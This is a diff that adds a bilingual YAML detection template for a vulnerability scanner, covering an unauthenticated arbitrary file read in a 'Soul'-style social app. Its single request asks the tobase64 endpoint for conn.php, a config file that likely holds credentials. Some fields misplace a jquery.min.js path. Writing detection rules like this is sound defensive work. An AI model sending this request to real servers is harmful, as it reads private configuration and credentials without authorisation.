@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1839
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /api/upload/tobase64?file=conn.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：未授权访问敏感接口，按状态码与响应特征判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: match
+    Content: ^[A-Za-z0-9+/]{32,}={0,2}
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 某仿soul欲音社交系统存在任意文件读取漏洞
+    Description: |-
+      "/public/style/admin/js/jquery.min.js"
+      判定依据：接口名即 `tobase64`（把读取到的文件内容 base64 返回），故判据 = 状态码 200 **且** 正文是纯 base64 块（`^[A-Za-z0-9+/]{32,}={0,2}`）。**已知欠债**：该产品在公开资料中查不到任何复现样本，"base64"这一形态来自接口语义推断，属**结构级**判据、置信度低；命中后必须人工解码确认是否读到目标文件。原规则只判状态码 200。
+      命中后仍需人工复核确认（特征匹配只证明“接口可达且回显了预期内容”，不等于可直接利用）。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: '"/public/style/admin/js/jquery.min.js"'
+  en:
+    Name: soul Unauthorized Access (Status-based)
+    Description: |-
+      Judgment basis: the endpoint is named `tobase64` (it returns the read file content base64-encoded), so the rule requires 200 AND a pure base64 block. **Known debt**: no public sample exists for this product; the base64 shape is inferred from the endpoint semantics — a low-confidence structural signature, so hits must be decoded and reviewed manually. The previous rule checked status 200 only.
+      A hit still needs manual confirmation (a signature match only shows the endpoint is reachable and returned the expected content, not that it is exploitable).
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: soul
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
